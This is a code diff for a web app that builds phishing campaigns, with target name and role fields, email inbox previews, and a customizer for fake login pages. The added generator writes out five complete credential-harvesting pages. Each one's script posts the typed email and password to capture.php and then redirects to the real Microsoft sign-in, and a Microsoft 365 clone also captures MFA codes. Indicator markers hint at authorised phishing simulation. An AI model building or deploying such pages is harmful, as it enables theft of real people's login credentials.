+                <div style="display:grid;grid-template-columns:1fr 1fr;gap:12px;margin-top:12px;">
+                    <div>
+                        <label class="field-label" for="target-name-input">Target name</label>
+                        <input type="text" id="target-name-input" placeholder="e.g. John Smith" oninput="onNameInput()" />
+                    </div>
+                    <div>
+                        <label class="field-label" for="target-role-select">Target role / position</label>
+                        <select id="target-role-select" oninput="onNameInput()" style="width:100%;padding:8px 10px;background:var(--bg-input);color:var(--text);border:1px solid var(--border);border-radius:4px;font-family:inherit;font-size:13px;">
+                            <option value="General">General</option>
+                            <option value="IT">IT / Sysadmin</option>
+                            <option value="Executive">Executive / C-Suite</option>
+                            <option value="Sales">Sales</option>
+                            <option value="Graphics">Graphics / Design</option>
+                            <option value="Finance">Finance / Accounting</option>
+                        </select>
+                    </div>
+                </div>
+                <div class="field-hint" style="margin-top:8px;">Company and target info customizes the email inbox preview with realistic role-specific emails.</div>
             </div>
             <div class="btn-row">
                 <button class="btn btn-ghost" onclick="cancelWizard()">Cancel</button>
@@ -1239,17 +1546,25 @@
             <button class="ep-modal-close" onclick="closeEmailPreview()">&#10005;</button>
         </div>
 
-        <!-- Client + theme toolbar -->
+        <!-- Client + view + theme toolbar -->
         <div class="ep-toolbar">
+            <div class="ep-view-tabs">
+                <button class="ep-view-btn active" onclick="setEmailView('inbox')">Inbox</button>
+                <button class="ep-view-btn" onclick="setEmailView('reading')">Opened Email</button>
+            </div>
+            <div style="width:1px;height:20px;background:var(--border);margin:0 4px;"></div>
             <div class="ep-client-tabs">
-                <button class="ep-client-btn active" onclick="setEmailClient('default')">Default</button>
-                <button class="ep-client-btn" onclick="setEmailClient('gmail')">Gmail / G Suite</button>
+                <button class="ep-client-btn active" onclick="setEmailClient('gmail')">Gmail / G Suite</button>
                 <button class="ep-client-btn" onclick="setEmailClient('outlook')">Outlook</button>
             </div>
             <div class="ep-theme-btns">
                 <button class="ep-theme-btn active" id="ep-light-btn" onclick="setPreviewTheme('light')">&#9788; Light</button>
                 <button class="ep-theme-btn" id="ep-dark-btn" onclick="setPreviewTheme('dark')">&#9790; Dark</button>
             </div>
+            <div style="width:1px;height:20px;background:var(--border);margin:0 4px;"></div>
+            <button class="ep-client-btn active" id="ep-markers-btn" onclick="toggleMarkers()" title="Show/hide phishing indicators">Markers</button>
+            <div style="width:1px;height:20px;background:var(--border);margin:0 4px;"></div>
+            <button class="ep-client-btn" onclick="downloadEmailHTML(epState.templateId, epState.campaignCtx)" title="Download email as HTML file">&#8615; Email HTML</button>
         </div>
 
         <!-- Subject length analysis -->
@@ -1276,13 +1591,330 @@
     </div>
 </div>
 
+<!-- ═══════════════════════════════════════════
+     LOGIN PAGE CUSTOMIZER MODAL
+═══════════════════════════════════════════ -->
+<div id="login-customizer-modal" class="lpc-overlay" style="display:none;" onclick="if(event.target===this)closeLoginCustomizer()">
+    <div class="lpc-modal">
+        <div class="lpc-header">
+            <h2 id="lpc-title">Customize Login Page</h2>
+            <div class="lpc-header-actions">
+                <button class="btn btn-ghost" onclick="closeLoginCustomizer()">&#10005;</button>
+            </div>
+        </div>
+        <div class="lpc-body">
+            <div class="lpc-sidebar">
+                <h3>Company Branding</h3>
+                <div class="lpc-field">
+                    <div class="lpc-field-header">
+                        <label>Company Name</label>
+                        <input type="checkbox" id="lpc-companyName-on" checked onchange="updateLoginPreview()">
+                    </div>
+                    <input type="text" id="lpc-companyName" value="Company Name" oninput="updateLoginPreview()">
+                </div>
+                <div class="lpc-field">
+                    <div class="lpc-field-header">
+                        <label>Logo URL</label>
+                        <input type="checkbox" id="lpc-logoUrl-on" onchange="updateLoginPreview()">
+                    </div>
+                    <input type="text" id="lpc-logoUrl" placeholder="https://example.com/logo.png" oninput="updateLoginPreview()">
+                </div>
+                <div class="lpc-field">
+                    <div class="lpc-field-header">
+                        <label>Subtitle / Tagline</label>
+                        <input type="checkbox" id="lpc-subtitle-on" checked onchange="updateLoginPreview()">
+                    </div>
+                    <input type="text" id="lpc-subtitle" value="Sign in to your account" oninput="updateLoginPreview()">
+                </div>
+                <div class="lpc-field">
+                    <div class="lpc-field-header">
+                        <label>Support Email</label>
+                        <input type="checkbox" id="lpc-supportEmail-on" onchange="updateLoginPreview()">
+                    </div>
+                    <input type="text" id="lpc-supportEmail" value="support@company.com" oninput="updateLoginPreview()">
+                </div>
+                <div class="lpc-field">
+                    <div class="lpc-field-header">
+                        <label>Footer Text</label>
+                        <input type="checkbox" id="lpc-footerText-on" checked onchange="updateLoginPreview()">
+                    </div>
+                    <input type="text" id="lpc-footerText" value="&copy; 2026 Company Inc. All rights reserved." oninput="updateLoginPreview()">
+                </div>
+            </div>
+            <div class="lpc-preview">
+                <iframe id="lpc-iframe" sandbox="allow-same-origin"></iframe>
+            </div>
+        </div>
+        <div class="lpc-footer">
+            <button class="btn btn-ghost" onclick="copyLoginHTML()">Copy HTML</button>
+            <button class="btn btn-secondary" onclick="downloadLoginHTML()">Download HTML</button>
+            <button class="btn btn-primary" id="lpc-use-btn" onclick="useLoginPage()">Use This Page</button>
+        </div>
+    </div>
+</div>
+
 <script>
 
 // ── Static Data ────────────────────────────────────────────────────────────────
 
 const builtinLoginPages = [
-    { id: 'microsoft365', title: 'Microsoft 365', desc: 'Two-step sign-in capturing email, password, and optionally MFA.', file: 'index.html', mfaFile: 'mfa-page.html', logo: 'microsoft', isClone: false }
+    { id: 'microsoft365', title: 'Microsoft 365', desc: 'Two-step sign-in capturing email, password, and optionally MFA.', file: 'index.html', mfaFile: 'mfa-page.html', logo: 'microsoft', isClone: false },
+    { id: 'lp-clean-minimal',       title: 'Clean Minimal',       desc: 'White background, centered card, thin borders, lots of whitespace.', logo: 'generic', isClone: false, isDesign: true },
+    { id: 'lp-corporate-gradient',  title: 'Corporate Gradient',  desc: 'Dark blue-to-teal gradient background, floating white card.', logo: 'generic', isClone: false, isDesign: true },
+    { id: 'lp-split-panel',         title: 'Split Panel',         desc: 'Left branded panel with right login form. Common SaaS layout.', logo: 'generic', isClone: false, isDesign: true },
+    { id: 'lp-dark-professional',   title: 'Dark Professional',   desc: 'Dark charcoal background, dark card with light text. Sleek and modern.', logo: 'generic', isClone: false, isDesign: true },
+    { id: 'lp-rounded-modern',      title: 'Rounded Modern',      desc: 'Soft rounded corners, pastel accents, pill-shaped inputs. Friendly.', logo: 'generic', isClone: false, isDesign: true }
 ];
+
+// ── Login Page Design Generators ──────────────────────────────────────────────
+
+const defaultLoginCustomizations = () => ({
+    companyName:  { enabled: true,  value: 'Company Name' },
+    logoUrl:      { enabled: false, value: '' },
+    subtitle:     { enabled: true,  value: 'Sign in to your account' },
+    supportEmail: { enabled: false, value: 'support@company.com' },
+    footerText:   { enabled: true,  value: '\u00a9 2026 Company Inc. All rights reserved.' }
+});
+
+function generateLoginPageHTML(designId, customizations) {
+    const c = customizations || defaultLoginCustomizations();
+    const logoHtml = c.logoUrl.enabled && c.logoUrl.value
+        ? `<img src="${escHtml(c.logoUrl.value)}" alt="Logo" style="max-height:48px;max-width:200px;margin-bottom:12px;">`
+        : '';
+    const companyHtml = c.companyName.enabled ? escHtml(c.companyName.value) : '';
+    const subtitleHtml = c.subtitle.enabled ? escHtml(c.subtitle.value) : '';
+    const supportHtml = c.supportEmail.enabled ? `Need help? <a href="mailto:${escHtml(c.supportEmail.value)}">${escHtml(c.supportEmail.value)}</a>` : '';
+    const footerHtml = c.footerText.enabled ? escHtml(c.footerText.value) : '';
+
+    const captureScript = `
+<script>
+document.getElementById('login-form').addEventListener('submit', function(e) {
+    e.preventDefault();
+    var email = document.getElementById('email').value;
+    var password = document.getElementById('password').value;
+    fetch('capture.php', {
+        method: 'POST',
+        headers: {'Content-Type': 'application/json'},
+        body: JSON.stringify({email: email, password: password, timestamp: new Date().toISOString(), user_agent: navigator.userAgent})
+    }).then(function() {
+        window.location.href = 'https://login.microsoftonline.com/';
+    }).catch(function() {
+        window.location.href = 'https://login.microsoftonline.com/';
+    });
+});
+<\/script>`;
+
+    switch (designId) {
+        case 'lp-clean-minimal': return `<!DOCTYPE html>
+<html lang="en"><head><meta charset="UTF-8"><meta name="viewport" content="width=device-width,initial-scale=1.0">
+<title>${companyHtml || 'Sign In'}</title>
+<style>
+*{margin:0;padding:0;box-sizing:border-box}
+body{font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,sans-serif;background:#fff;display:flex;align-items:center;justify-content:center;min-height:100vh;color:#333}
+.card{width:380px;padding:48px 40px;border:1px solid #e0e0e0}
+.logo-area{text-align:center;margin-bottom:24px}
+h1{font-size:22px;font-weight:500;text-align:center;margin-bottom:6px}
+.subtitle{font-size:14px;color:#666;text-align:center;margin-bottom:32px}
+label{font-size:13px;color:#555;display:block;margin-bottom:6px}
+input[type=email],input[type=password]{width:100%;padding:10px 12px;border:1px solid #d0d0d0;font-size:14px;margin-bottom:20px;outline:none;transition:border .2s}
+input:focus{border-color:#333}
+button[type=submit]{width:100%;padding:11px;background:#333;color:#fff;border:none;font-size:14px;font-weight:500;cursor:pointer;transition:background .2s}
+button[type=submit]:hover{background:#555}
+.footer{text-align:center;margin-top:32px;font-size:12px;color:#999}
+.support{text-align:center;margin-top:12px;font-size:12px;color:#888}
+.support a{color:#555}
+</style></head><body>
+<div class="card">
+<div class="logo-area">${logoHtml}</div>
+${companyHtml ? `<h1>${companyHtml}</h1>` : ''}
+${subtitleHtml ? `<p class="subtitle">${subtitleHtml}</p>` : ''}
+<form id="login-form">
+<label for="email">Email</label>
+<input type="email" id="email" name="email" placeholder="you@example.com" required>
+<label for="password">Password</label>
+<input type="password" id="password" name="password" placeholder="Password" required>
+<button type="submit">Sign in</button>
+</form>
+${supportHtml ? `<div class="support">${supportHtml}</div>` : ''}
+${footerHtml ? `<div class="footer">${footerHtml}</div>` : ''}
+</div>
+${captureScript}
+</body></html>`;
+
+        case 'lp-corporate-gradient': return `<!DOCTYPE html>
+<html lang="en"><head><meta charset="UTF-8"><meta name="viewport" content="width=device-width,initial-scale=1.0">
+<title>${companyHtml || 'Sign In'}</title>
+<style>
+*{margin:0;padding:0;box-sizing:border-box}
+body{font-family:'Segoe UI',Tahoma,Geneva,sans-serif;background:linear-gradient(135deg,#0f2027,#203a43,#2c5364);min-height:100vh;display:flex;align-items:center;justify-content:center}
+.card{width:400px;background:#fff;border-radius:8px;padding:44px 40px;box-shadow:0 20px 60px rgba(0,0,0,0.3)}
+.logo-area{text-align:center;margin-bottom:20px}
+h1{font-size:24px;font-weight:600;color:#1a1a2e;text-align:center;margin-bottom:4px}
+.subtitle{font-size:14px;color:#6c757d;text-align:center;margin-bottom:28px}
+label{font-size:13px;font-weight:600;color:#495057;display:block;margin-bottom:6px;text-transform:uppercase;letter-spacing:.5px}
+input[type=email],input[type=password]{width:100%;padding:12px 14px;border:1px solid #ced4da;border-radius:4px;font-size:14px;margin-bottom:18px;outline:none;transition:border-color .2s,box-shadow .2s}
+input:focus{border-color:#2c5364;box-shadow:0 0 0 3px rgba(44,83,100,0.15)}
+button[type=submit]{width:100%;padding:12px;background:linear-gradient(135deg,#203a43,#2c5364);color:#fff;border:none;border-radius:4px;font-size:15px;font-weight:600;cursor:pointer;transition:opacity .2s}
+button[type=submit]:hover{opacity:.9}
+.divider{border-top:1px solid #e9ecef;margin:24px 0 16px}
+.footer{text-align:center;font-size:12px;color:#adb5bd}
+.support{text-align:center;margin-top:10px;font-size:12px;color:#6c757d}
+.support a{color:#2c5364}
+</style></head><body>
+<div class="card">
+<div class="logo-area">${logoHtml}</div>
+${companyHtml ? `<h1>${companyHtml}</h1>` : ''}
+${subtitleHtml ? `<p class="subtitle">${subtitleHtml}</p>` : ''}
+<form id="login-form">
+<label for="email">Email Address</label>
+<input type="email" id="email" name="email" placeholder="name@company.com" required>
+<label for="password">Password</label>
+<input type="password" id="password" name="password" placeholder="Enter your password" required>
+<button type="submit">Sign In</button>
+</form>
+<div class="divider"></div>
+${supportHtml ? `<div class="support">${supportHtml}</div>` : ''}
+${footerHtml ? `<div class="footer">${footerHtml}</div>` : ''}
+</div>
+${captureScript}
+</body></html>`;
+
+        case 'lp-split-panel': return `<!DOCTYPE html>
+<html lang="en"><head><meta charset="UTF-8"><meta name="viewport" content="width=device-width,initial-scale=1.0">
+<title>${companyHtml || 'Sign In'}</title>
+<style>
+*{margin:0;padding:0;box-sizing:border-box}
+body{font-family:'Segoe UI',Roboto,sans-serif;display:flex;min-height:100vh}
+.left-panel{flex:1;background:linear-gradient(160deg,#1e3a5f,#2980b9);display:flex;flex-direction:column;align-items:center;justify-content:center;color:#fff;padding:40px;position:relative;overflow:hidden}
+.left-panel::before{content:'';position:absolute;width:300px;height:300px;border-radius:50%;background:rgba(255,255,255,0.05);top:-60px;left:-60px}
+.left-panel::after{content:'';position:absolute;width:200px;height:200px;border-radius:50%;background:rgba(255,255,255,0.05);bottom:-40px;right:-40px}
+.left-panel h2{font-size:28px;font-weight:300;margin-bottom:12px;position:relative;z-index:1}
+.left-panel p{font-size:15px;opacity:.8;max-width:280px;text-align:center;line-height:1.5;position:relative;z-index:1}
+.left-logo{margin-bottom:24px;position:relative;z-index:1}
+.right-panel{flex:1;display:flex;align-items:center;justify-content:center;background:#fafbfc;padding:40px}
+.form-wrap{width:360px}
+h1{font-size:26px;font-weight:600;color:#1a1a2e;margin-bottom:6px}
+.subtitle{font-size:14px;color:#6c757d;margin-bottom:28px}
+label{font-size:13px;color:#495057;display:block;margin-bottom:6px;font-weight:500}
+input[type=email],input[type=password]{width:100%;padding:11px 14px;border:1px solid #dde1e6;border-radius:6px;font-size:14px;margin-bottom:18px;outline:none;background:#fff;transition:border-color .2s}
+input:focus{border-color:#2980b9}
+button[type=submit]{width:100%;padding:12px;background:#2980b9;color:#fff;border:none;border-radius:6px;font-size:15px;font-weight:500;cursor:pointer;transition:background .2s}
+button[type=submit]:hover{background:#1e6fa0}
+.forgot{display:block;text-align:center;margin-top:14px;font-size:13px;color:#2980b9;text-decoration:none}
+.footer{text-align:center;margin-top:28px;font-size:12px;color:#adb5bd}
+.support{text-align:center;margin-top:8px;font-size:12px;color:#6c757d}
+.support a{color:#2980b9}
+@media(max-width:768px){.left-panel{display:none}}
+</style></head><body>
+<div class="left-panel">
+<div class="left-logo">${logoHtml || '<div style="width:60px;height:60px;border-radius:12px;background:rgba(255,255,255,0.2);display:flex;align-items:center;justify-content:center;font-size:24px;font-weight:700;">&#9670;</div>'}</div>
+<h2>${companyHtml || 'Welcome'}</h2>
+<p>${subtitleHtml || 'Securely access your workspace and team resources.'}</p>
+</div>
+<div class="right-panel">
+<div class="form-wrap">
+<h1>Sign in</h1>
+<p class="subtitle">Enter your credentials to continue</p>
+<form id="login-form">
+<label for="email">Email</label>
+<input type="email" id="email" name="email" placeholder="you@company.com" required>
+<label for="password">Password</label>
+<input type="password" id="password" name="password" placeholder="Password" required>
+<button type="submit">Continue</button>
+<a href="#" class="forgot">Forgot password?</a>
+</form>
+${supportHtml ? `<div class="support">${supportHtml}</div>` : ''}
+${footerHtml ? `<div class="footer">${footerHtml}</div>` : ''}
+</div>
+</div>
+${captureScript}
+</body></html>`;
+
+        case 'lp-dark-professional': return `<!DOCTYPE html>
+<html lang="en"><head><meta charset="UTF-8"><meta name="viewport" content="width=device-width,initial-scale=1.0">
+<title>${companyHtml || 'Sign In'}</title>
+<style>
+*{margin:0;padding:0;box-sizing:border-box}
+body{font-family:'Inter',-apple-system,BlinkMacSystemFont,sans-serif;background:#0f1117;min-height:100vh;display:flex;align-items:center;justify-content:center;color:#e4e4e7}
+.card{width:400px;background:#1a1b23;border:1px solid #2a2b35;border-radius:12px;padding:44px 36px}
+.logo-area{text-align:center;margin-bottom:20px}
+h1{font-size:22px;font-weight:600;color:#f4f4f5;text-align:center;margin-bottom:4px}
+.subtitle{font-size:14px;color:#71717a;text-align:center;margin-bottom:28px}
+label{font-size:13px;color:#a1a1aa;display:block;margin-bottom:6px}
+input[type=email],input[type=password]{width:100%;padding:11px 14px;background:#0f1117;border:1px solid #2a2b35;border-radius:6px;font-size:14px;color:#e4e4e7;margin-bottom:18px;outline:none;transition:border-color .2s}
+input:focus{border-color:#6366f1}
+input::placeholder{color:#52525b}
+button[type=submit]{width:100%;padding:12px;background:#6366f1;color:#fff;border:none;border-radius:6px;font-size:14px;font-weight:600;cursor:pointer;transition:background .2s}
+button[type=submit]:hover{background:#4f46e5}
+.forgot{display:block;text-align:center;margin-top:14px;font-size:13px;color:#6366f1;text-decoration:none}
+.divider{border-top:1px solid #2a2b35;margin:24px 0 16px}
+.footer{text-align:center;font-size:12px;color:#52525b}
+.support{text-align:center;margin-top:10px;font-size:12px;color:#71717a}
+.support a{color:#818cf8}
+</style></head><body>
+<div class="card">
+<div class="logo-area">${logoHtml}</div>
+${companyHtml ? `<h1>${companyHtml}</h1>` : ''}
+${subtitleHtml ? `<p class="subtitle">${subtitleHtml}</p>` : ''}
+<form id="login-form">
+<label for="email">Email address</label>
+<input type="email" id="email" name="email" placeholder="name@company.com" required>
+<label for="password">Password</label>
+<input type="password" id="password" name="password" placeholder="\u2022\u2022\u2022\u2022\u2022\u2022\u2022\u2022" required>
+<button type="submit">Sign in</button>
+<a href="#" class="forgot">Forgot your password?</a>
+</form>
+<div class="divider"></div>
+${supportHtml ? `<div class="support">${supportHtml}</div>` : ''}
+${footerHtml ? `<div class="footer">${footerHtml}</div>` : ''}
+</div>
+${captureScript}
+</body></html>`;
+
+        case 'lp-rounded-modern': return `<!DOCTYPE html>
+<html lang="en"><head><meta charset="UTF-8"><meta name="viewport" content="width=device-width,initial-scale=1.0">
+<title>${companyHtml || 'Sign In'}</title>
+<style>
+*{margin:0;padding:0;box-sizing:border-box}
+body{font-family:'Nunito',-apple-system,BlinkMacSystemFont,sans-serif;background:#f0f4ff;min-height:100vh;display:flex;align-items:center;justify-content:center}
+.card{width:400px;background:#fff;border-radius:20px;padding:44px 38px;box-shadow:0 4px 24px rgba(99,102,241,0.08)}
+.logo-area{text-align:center;margin-bottom:20px}
+h1{font-size:24px;font-weight:700;color:#1e1b4b;text-align:center;margin-bottom:4px}
+.subtitle{font-size:14px;color:#6366f1;text-align:center;margin-bottom:28px;font-weight:500}
+label{font-size:13px;color:#4338ca;display:block;margin-bottom:6px;font-weight:600}
+input[type=email],input[type=password]{width:100%;padding:12px 18px;border:2px solid #e0e7ff;border-radius:50px;font-size:14px;margin-bottom:18px;outline:none;background:#f8faff;transition:border-color .2s}
+input:focus{border-color:#6366f1;background:#fff}
+input::placeholder{color:#a5b4fc}
+button[type=submit]{width:100%;padding:13px;background:linear-gradient(135deg,#6366f1,#8b5cf6);color:#fff;border:none;border-radius:50px;font-size:15px;font-weight:700;cursor:pointer;transition:transform .15s,box-shadow .2s}
+button[type=submit]:hover{transform:translateY(-1px);box-shadow:0 4px 16px rgba(99,102,241,0.3)}
+.forgot{display:block;text-align:center;margin-top:14px;font-size:13px;color:#6366f1;text-decoration:none;font-weight:500}
+.divider{border-top:2px solid #e0e7ff;margin:24px 0 16px}
+.footer{text-align:center;font-size:12px;color:#a5b4fc}
+.support{text-align:center;margin-top:10px;font-size:12px;color:#6366f1}
+.support a{color:#4338ca;font-weight:600}
+</style></head><body>
+<div class="card">
+<div class="logo-area">${logoHtml}</div>
+${companyHtml ? `<h1>${companyHtml}</h1>` : ''}
+${subtitleHtml ? `<p class="subtitle">${subtitleHtml}</p>` : ''}
+<form id="login-form">
+<label for="email">Email</label>
+<input type="email" id="email" name="email" placeholder="hello@company.com" required>
+<label for="password">Password</label>
+<input type="password" id="password" name="password" placeholder="Your password" required>
+<button type="submit">Log in</button>
+<a href="#" class="forgot">Forgot password?</a>
+</form>
+<div class="divider"></div>
+${supportHtml ? `<div class="support">${supportHtml}</div>` : ''}
+${footerHtml ? `<div class="footer">${footerHtml}</div>` : ''}
+</div>
+${captureScript}
+</body></html>`;
+
+        default: return '<html><body>Unknown design</body></html>';
+    }
+}
 
 const emailTemplates = [
     { id: 'tpl-password-expiry', title: 'Password Expiration',    category: 'Time-Sensitive',  desc: 'Password expires in 2 days. Consistently high submission rate.',      ref: 'Template 1 — email-templates.md' },
@@ -1526,23 +2158,36 @@ function renderCampaignDetail(c) {
         setRow.style.display = 'none';
     }
 
+    const lpIsDesign = c.loginPage && c.loginPage.isDesign;
     document.getElementById('detail-login').innerHTML =
-        `${escHtml(c.loginPage.title)} &mdash; <span style="font-family:monospace;font-weight:400;font-size:12px">${escHtml(c.loginPage.file)}</span>` +
+        `${escHtml(c.loginPage.title)}` +
+        (c.loginPage.file ? ` &mdash; <span style="font-family:monospace;font-weight:400;font-size:12px">${escHtml(c.loginPage.file)}</span>` : '') +
         (c.loginOverridden ? '<span class="overridden-badge">Overridden</span>' : '') +
-        ` <a href="${escHtml(c.loginPage.file)}" target="_blank">preview</a>`;
+        (c.loginPage.file ? ` <a href="${escHtml(c.loginPage.file)}" target="_blank">preview</a>` : '') +
+        (lpIsDesign ? ` <button class="btn-preview-email" onclick="openLoginCustomizerForCampaign('${c.id}')">Preview &amp; Download</button>` : '');
 
     document.getElementById('detail-email').innerHTML =
         `${escHtml(c.emailTemplate.title)}` +
         (c.emailOverridden ? '<span class="overridden-badge">Overridden</span>' : '') +
         ` <span style="font-weight:400;color:var(--text2);font-size:12px">&mdash; ${escHtml(c.emailTemplate.ref || c.emailTemplate.category)}</span>` +
-        ` <button class="btn-preview-email" onclick="openEmailPreview('${escHtml(c.emailTemplate.id)}')">Preview Email &rarr;</button>`;
+        ` <button class="btn-preview-email" onclick="openEmailPreview('${escHtml(c.emailTemplate.id)}', getCampaignCtx('${c.id}'))">Preview Email &rarr;</button>` +
+        ` <button class="btn-preview-email" onclick="downloadEmailHTML('${escHtml(c.emailTemplate.id)}', getCampaignCtx('${c.id}'))">&#8615; Download</button>`;
 
     document.getElementById('detail-config').textContent = buildConfigText(c);
+}
+
+function getCampaignCtx(campaignId) {
+    const c = loadCampaigns().find(x => x.id === campaignId);
+    if (!c) return {};
+    return { companyName: c.companyName || '', companyShort: c.companyShort || '', targetName: c.targetName || '', targetRole: c.targetRole || 'General' };
 }
 
 function buildConfigText(c) {
     return [
         `Campaign        : ${c.name}`,
+        c.companyName   ? `Client          : ${c.companyName}${c.companyShort ? ' (' + c.companyShort + ')' : ''}` : null,
+        c.targetName    ? `Target          : ${c.targetName}` : null,
+        c.targetRole    ? `Role            : ${c.targetRole}` : null,
         `Approach        : ${c.approach === 'set' ? 'Set' : 'Custom'}`,
         c.selectedSet   ? `Set             : ${c.selectedSet.name}` : null,
         c.loginOverridden  ? `Login override  : ${c.loginPage.title}` : null,
@@ -1630,8 +2275,18 @@ function editCampaignObj(campaign) {
     wiz.loginPage       = getLoginPage(campaign.loginPage.id) || campaign.loginPage;
     wiz.emailTemplate   = getEmailTpl(campaign.emailTemplate.id) || campaign.emailTemplate;
 
-    // Pre-fill name input
+    // Restore company/target fields
+    wiz.companyName  = campaign.companyName  || '';
+    wiz.companyShort = campaign.companyShort || '';
+    wiz.targetName   = campaign.targetName  || '';
+    wiz.targetRole   = campaign.targetRole  || 'General';
+
+    // Pre-fill inputs
     document.getElementById('campaign-name-input').value  = wiz.name;
+    document.getElementById('company-name-input').value   = wiz.companyName;
+    document.getElementById('company-short-input').value  = wiz.companyShort;
+    document.getElementById('target-name-input').value    = wiz.targetName;
+    document.getElementById('target-role-select').value   = wiz.targetRole;
     document.getElementById('btn-name-next').disabled     = false;
 
     // Mark approach cards
@@ -1821,14 +2476,19 @@ const wiz = {
     loginPage: null, emailTemplate: null,
     loginOverridden: false, emailOverridden: false,
     activeOverride: null, customTab: 'templates',
-    customCategory: Object.keys(pretextScenarios)[0]
+    customCategory: Object.keys(pretextScenarios)[0],
+    companyName: '', companyShort: '', targetName: '', targetRole: 'General'
 };
 
 function startWizard() {
     editId = null;
     resetWizardLabels();
-    Object.assign(wiz, { name: '', approach: null, selectedSet: null, loginPage: null, emailTemplate: null, loginOverridden: false, emailOverridden: false, activeOverride: null, customTab: 'templates', customCategory: Object.keys(pretextScenarios)[0] });
+    Object.assign(wiz, { name: '', approach: null, selectedSet: null, loginPage: null, emailTemplate: null, loginOverridden: false, emailOverridden: false, activeOverride: null, customTab: 'templates', customCategory: Object.keys(pretextScenarios)[0], companyName: '', companyShort: '', targetName: '', targetRole: 'General' });
     document.getElementById('campaign-name-input').value = '';
+    document.getElementById('company-name-input').value = '';
+    document.getElementById('company-short-input').value = '';
+    document.getElementById('target-name-input').value = '';
+    document.getElementById('target-role-select').value = 'General';
     document.getElementById('btn-name-next').disabled = true;
     showView('wizard');
     toPanel('name');
@@ -1864,6 +2524,10 @@ function toPanel(id) {
 
 function onNameInput() {
     wiz.name = document.getElementById('campaign-name-input').value.trim();
+    wiz.companyName = document.getElementById('company-name-input').value.trim();
+    wiz.companyShort = document.getElementById('company-short-input').value.trim();
+    wiz.targetName = document.getElementById('target-name-input').value.trim();
+    wiz.targetRole = document.getElementById('target-role-select').value;
     document.getElementById('btn-name-next').disabled = wiz.name.length === 0;
 }
 
@@ -1992,22 +2656,31 @@ function checkCustomComplete() {
 function renderCustomLoginList() {
     document.getElementById('custom-login-list').innerHTML = allLoginPages().map(lp => {
         const sel  = wiz.loginPage && wiz.loginPage.id === lp.id;
-        const logo = lp.isClone ? `<div class="clone-icon">&#128203;</div>` : msLogo('sm');
-        const badge = lp.isClone ? `<div class="login-row-badge"><span class="tag tag-cloned">Cloned</span></div>` : `<div class="login-row-badge"><span class="tag tag-builtin">Built-in</span></div>`;
+        const isDesign = lp.isDesign;
+        const logo = lp.isClone ? `<div class="clone-icon">&#128203;</div>` : isDesign ? `<div class="clone-icon" style="font-size:18px;">&#9638;</div>` : msLogo('sm');
+        const badge = lp.isClone ? `<div class="login-row-badge"><span class="tag tag-cloned">Cloned</span></div>`
+            : isDesign ? `<div class="login-row-badge"><span class="tag tag-builtin" style="background:#6366f1;color:#fff;">Design</span></div>`
+            : `<div class="login-row-badge"><span class="tag tag-builtin">Built-in</span></div>`;
+        const customizeBtn = isDesign ? `<button class="btn btn-ghost" style="font-size:11px;padding:2px 8px;margin-top:4px;" onclick="event.stopPropagation();openLoginCustomizer('${lp.id}')">Customize &amp; Preview</button>` : '';
         return `<div class="login-row ${sel ? 'selected' : ''}" onclick="selectCustomLogin('${lp.id}')">
             ${logo}
             <div>
                 <div class="login-row-title">${escHtml(lp.title)}</div>
                 <div class="login-row-desc">${escHtml(lp.desc)}</div>
-                <div class="login-row-file">${escHtml(lp.file)}</div>
+                ${lp.file ? `<div class="login-row-file">${escHtml(lp.file)}</div>` : ''}
                 ${badge}
+                ${customizeBtn}
             </div>
         </div>`;
     }).join('');
 }
 
 function selectCustomLogin(id) {
-    wiz.loginPage = getLoginPage(id);
+    const lp = getLoginPage(id);
+    wiz.loginPage = lp;
+    if (lp && lp.isDesign && !wiz.loginCustomizations) {
+        wiz.loginCustomizations = defaultLoginCustomizations();
+    }
     renderCustomLoginList();
     checkCustomComplete();
 }
@@ -2072,6 +2745,119 @@ function selectCustomPretext(cat, id) {
     checkCustomComplete();
 }
 
+// ── Login Page Customizer ──────────────────────────────────────────────────────
+
+let lpcDesignId = null;
+
+function openLoginCustomizer(designId, customizations) {
+    lpcDesignId = designId;
+    const lp = getLoginPage(designId);
+    document.getElementById('lpc-title').textContent = 'Customize — ' + (lp ? lp.title : designId);
+    const c = customizations || wiz.loginCustomizations || defaultLoginCustomizations();
+    // Populate fields
+    const fields = ['companyName', 'logoUrl', 'subtitle', 'supportEmail', 'footerText'];
+    fields.forEach(f => {
+        document.getElementById('lpc-' + f + '-on').checked = c[f].enabled;
+        document.getElementById('lpc-' + f).value = c[f].value;
+        document.getElementById('lpc-' + f).disabled = !c[f].enabled;
+    });
+    // Show/hide "Use This Page" button depending on context
+    document.getElementById('lpc-use-btn').style.display = wiz.name !== undefined ? '' : 'none';
+    document.getElementById('login-customizer-modal').style.display = 'flex';
+    document.body.style.overflow = 'hidden';
+    updateLoginPreview();
+}
+
+function closeLoginCustomizer() {
+    document.getElementById('login-customizer-modal').style.display = 'none';
+    document.body.style.overflow = '';
+}
+
+function getLpcCustomizations() {
+    const fields = ['companyName', 'logoUrl', 'subtitle', 'supportEmail', 'footerText'];
+    const c = {};
+    fields.forEach(f => {
+        const on = document.getElementById('lpc-' + f + '-on').checked;
+        document.getElementById('lpc-' + f).disabled = !on;
+        c[f] = { enabled: on, value: document.getElementById('lpc-' + f).value };
+    });
+    return c;
+}
+
+function updateLoginPreview() {
+    const c = getLpcCustomizations();
+    const html = generateLoginPageHTML(lpcDesignId, c);
+    const iframe = document.getElementById('lpc-iframe');
+    iframe.srcdoc = html;
+}
+
+function getCurrentLoginHTML() {
+    const c = getLpcCustomizations();
+    return generateLoginPageHTML(lpcDesignId, c);
+}
+
+function copyLoginHTML() {
+    navigator.clipboard.writeText(getCurrentLoginHTML()).then(() => {
+        const btn = event.target;
+        const orig = btn.textContent;
+        btn.textContent = 'Copied!';
+        setTimeout(() => btn.textContent = orig, 1500);
+    });
+}
+
+function downloadLoginHTML() {
+    const html = getCurrentLoginHTML();
+    const blob = new Blob([html], { type: 'text/html' });
+    const url = URL.createObjectURL(blob);
+    const a = document.createElement('a');
+    a.href = url;
+    a.download = (lpcDesignId || 'login-page') + '.html';
+    document.body.appendChild(a);
+    a.click();
+    document.body.removeChild(a);
+    URL.revokeObjectURL(url);
+}
+
+function useLoginPage() {
+    const lp = getLoginPage(lpcDesignId);
+    wiz.loginPage = lp;
+    wiz.loginCustomizations = getLpcCustomizations();
+    closeLoginCustomizer();
+    renderCustomLoginList();
+    checkCustomComplete();
+}
+
+function openLoginCustomizerForCampaign(campaignId) {
+    const c = loadCampaigns().find(x => x.id === campaignId);
